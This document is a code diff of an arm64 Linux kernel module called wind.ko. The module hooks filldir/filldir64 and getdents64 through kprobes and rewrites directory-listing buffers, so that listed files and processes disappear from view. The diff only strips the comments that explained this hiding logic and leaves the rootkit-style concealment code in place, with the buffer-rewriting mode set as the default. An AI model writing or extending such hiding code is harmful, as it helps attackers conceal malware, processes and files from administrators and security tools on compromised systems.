@@ -42,24 +42,12 @@ static int   hidden_pid_count = 0;
 
 static const char dot_name[] = ".";
 
-/*
- * 隐藏功能总开关。insmod wind.ko hide_enable=0 可整块关掉:
- * 开机脚本里只要带上它, 隐藏探针一个都不注册, 用来在开不了机时排除
- * hide 这一路的嫌疑。
- */
+
 static bool hide_enable = true;
 module_param_named(hide_enable, hide_enable, bool, 0644);
 MODULE_PARM_DESC(hide_enable, "1=启用文件/进程隐藏(默认), 0=只登记不挂探针");
 
-/*
- * hide_mode: 隐藏的实现方式
- *   0 = 关闭
- *   1 = filldir 探针(默认; 不改目录枚举逻辑, 最安全, 但部分内核对
- *       static 的 filldir64 探针挂得上却不命中)
- *   2 = getdents64 返回后重写用户缓冲(只动调用者的 dirent 缓冲区,
- *       完全不碰内核 dir_context; 需要手动打开:
- *       insmod wind.ko hide_mode=2)
- */
+
 static int hide_mode = 2;
 module_param_named(hide_mode, hide_mode, int, 0644);
 MODULE_PARM_DESC(hide_mode, "0=off 1=filldir 探针(默认) 2=getdents64 缓冲重写");
@@ -92,12 +80,7 @@ static int ensure_registered(void)
 	if (kp_filldir_n)
 		return 0;
 
-	/*
-	 * 两个候选都挂, 而不是挂上第一个就返回:
-	 * getdents64 走 filldir64, 老的 getdents/某些内核只剩 filldir。
-	 * 只挂 filldir64 时, 如果系统实际调的是 filldir, 探针永远不命中,
-	 * 但 register 又是成功的 —— 表现就是"隐藏无效但返回 0"。
-	 */
+	
 	ret = -ENOENT;
 	for (i = 0; i < (int)ARRAY_SIZE(cands); i++)
 	{
@@ -193,12 +176,7 @@ static int filldir64_pre_handler(struct kprobe *p, struct pt_regs *regs)
 	return 0;
 }
 
-/* ---------------- hide_mode=2: getdents64 返回缓冲重写 ----------------
- * kretprobe __arm64_sys_getdents64(fd, dirent, count):
- * 系统调用返回后, 在用户缓冲里把命中隐藏名单的 linux_dirent64 项删掉,
- * 后面的项前移, 并修正返回值。全程只碰调用者的用户内存, 不改内核的
- * dir_context/actor, 不可能影响别的进程的目录枚举。
- */
+
 struct hide_gd_args {
 	void __user *buf;
 	unsigned int count;
@@ -213,13 +191,7 @@ static int hide_gd_entry(struct kretprobe_instance *ri, struct pt_regs *regs)
 	struct hide_gd_args *a = (void *)ri->data;
 	struct pt_regs *uregs;
 
-	/*
-	 * arm64 带 CONFIG_ARCH_HAS_SYSCALL_WRAPPER: 系统调用表里存的是
-	 * __arm64_sys_getdents64(const struct pt_regs *)，只有一个参数。
-	 * 所以 x0 是"用户态 pt_regs 指针"，真正的 fd/dirent/count 在
-	 * 它指向的 regs->regs[0..2] 里。直接读 kprobe 的 regs->regs[1]
-	 * 拿到的是垃圾，之前 calls=0 就是这个原因。
-	 */
+	
 	uregs = (struct pt_regs *)regs->regs[0];
 	g_wind_hide_entry++;
 	if (!uregs)
